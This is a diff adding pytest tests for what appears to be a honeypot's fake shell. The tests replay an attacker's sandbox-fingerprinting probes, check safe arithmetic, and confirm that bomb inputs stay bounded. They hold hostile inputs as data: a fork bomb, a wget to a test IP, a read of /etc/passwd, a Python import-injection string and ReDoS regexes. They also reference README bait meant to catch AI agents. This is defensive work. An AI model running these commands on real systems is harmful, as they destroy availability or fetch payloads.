@@ -4,6 +4,7 @@ from __future__ import annotations
 import ast
 import importlib.util
 import json
+import re
 from pathlib import Path
 
 from plughub import intel as im
@@ -81,3 +82,50 @@ def test_readme_bait_for_agents():
     assert attacker.AGENT_ONLY.search(readme) and fake.shell("verify-7f3a") == "ok"
     assert fake.shell("cat nope.txt").endswith("No such file or directory") and fake.shell("head -n 1 deploy.sh").startswith("#!/bin/bash")
     assert attacker.AGENT_ONLY.search(fake.TOOLS[0]["name"])
+
+
+H = "check_db9e7389f03e1612c0dfac56acc2383c"
+Q = """'"'"'"""
+
+
+def test_passes_the_real_probe():
+    """真的攻擊者（2026-12-23）拿來測是不是真電腦的六題。"""
+    p = lambda s: fake.shell_raw(f"sh -c '{s}'")  # noqa: E731
+    assert p(f'printf {Q}\\n%s|%s\\n{Q} {Q}{H}_small_control{Q} {Q}{H}{Q}') == f"\n{H}_small_control|{H}\n"
+    assert p(f'printf {Q}\\n%s|%s\\n{Q} {Q}{H}_small_math{Q} "$((391*839+60))"') == f"\n{H}_small_math|328109\n"
+    assert re.fullmatch(rf"\n{H}_small_pid\|\d+\n", p(f'printf {Q}\\n%s|%s\\n{Q} {Q}{H}_small_pid{Q} "$$"'))
+    assert p(f'set -- {Q}{H}_arg1{Q} {Q}{H}_arg2{Q}; printf {Q}\\n%s|%s\\n{Q} {Q}{H}_small_positional{Q} "$#|$1|$2"') == f"\n{H}_small_positional|2|{H}_arg1|{H}_arg2\n"
+    f = f'f_{H}() {{ printf {Q}\\n%s|%s\\n{Q} {Q}{H}_small_function{Q} "$1|$#"; }}; f_{H} {Q}{H}_function_value{Q}'
+    assert p(f) == f"\n{H}_small_function|{H}_function_value|1\n"
+    assert p(f'printf {Q}\\n%s\\n{Q} {Q}{H}_small_done{Q}') == f"\n{H}_small_done\n"
+    assert fake.shell_raw(f"echo; echo '{H}_transport_done'") == f"\n{H}_transport_done\n"
+    assert fake.shell_raw("uname -m | awk '{printf $1}'") == "x86_64"
+    assert fake.shell("uptime | grep -ohe 'up .*' | sed 's/,//g' | awk '{ print $2\" \"$3 }'") == "42 days"
+    assert fake.shell("echo Hi | cat -n") == "     1\tHi" and fake.shell("ps | grep '[Mm]iner'") == ""
+
+
+def test_calc():
+    c = fake.calc
+    assert c("391*839+60") == 328109 and c("2+3*4") == 14 and c("(2+3)*4") == 20 and c("-7/2") == -3 and c("-7%3") == -1 and c("10-3-2") == 5
+    assert c("9223372036854775807") is None and c("999999999999999999*99") == (999999999999999999 * 99 + 2**63) % 2**64 - 2**63  # 跟 shell 一樣會繞回來
+    for bad in ("", "1/0", "2**9999999", "1+", "(1", "1)", "a", "__import__('os')", "9" * 500, "(" * 150, "1 2", "1;2"):
+        assert c(bad) is None
+    assert fake.shell("x=5; echo $((x*2+1)) $x '$x'") == "11 5 $x"
+
+
+def test_shell_logic():
+    assert fake.shell("false && echo a || echo b") == "b" and fake.shell("wget http://203.0.113.9/x && echo got").count("got") == 0
+    assert fake.shell("cat nope 2>/dev/null; echo hi > /tmp/x; echo $(whoami)") == "root"
+    assert fake.shell("cat /etc/passwd > /tmp/a 2>&1") == ""
+    assert fake.shell("echo 'a;b|c' && echo \"$HOME\"") == "a;b|c\n/root"
+    assert "No such file" in fake.shell("/ip cloud print")
+
+
+def test_bombs_stop_fast():
+    import time
+    t = time.time()
+    for s in (":(){ :|:& };:", "f(){ f; f; }; f", "f(){ echo $(f)$(f); }; f", "$(" * 2000, "{" * 4000, "sh -c " * 600, "'" * 4001, '"$(' * 1000,
+              "echo " + "$((" * 1000, "grep '(a+)+$'", "echo aaaaaaaaaaaaaaaaaaaaaaaa | grep '(a+)+$'", "printf %s%s%s " + "a " * 1500, "printf '%999s'", "a=" + "b" * 4000 + ";" + "a=$a$a;" * 40 + "echo $a",
+              "echo " + "a" * 4000 + " | sed 's/a/bbbbbbbbbbbbbbbbbbbb/g' | sed 's/b/cccccccccccccccc/g'"):
+        assert len(fake.shell(s)) <= 4000
+    assert time.time() - t < 3
